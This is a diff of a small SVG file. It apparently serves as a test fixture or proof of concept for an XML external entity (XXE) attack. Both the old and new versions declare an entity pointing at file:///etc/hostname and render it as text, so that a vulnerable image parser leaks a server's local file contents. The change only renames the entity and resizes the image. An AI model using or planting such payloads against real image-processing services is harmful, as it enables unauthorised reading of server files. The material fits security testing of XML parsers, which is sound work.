@@ -1,8 +1,7 @@
-<?xml version="1.0" encoding="UTF-8"?>
-<!DOCTYPE svg [
-  <!ENTITY hostname SYSTEM "file:///etc/hostname">
+<?xml version="1.0" standalone="yes"?>
+<!DOCTYPE foo [
+  <!ENTITY xxe SYSTEM "file:///etc/hostname">
 ]>
-<svg width="500" height="200" xmlns="http://www.w3.org/2000/svg">
-  <rect width="500" height="200" fill="white"/>
-  <text font-size="24" x="10" y="40" fill="black">&hostname;</text>
+<svg width="128" height="128" xmlns="http://www.w3.org/2000/svg" xmlns:xlink="http://www.w3.org/1999/xlink">
+  <text font-size="16" x="0" y="16">&xxe;</text>
 </svg>
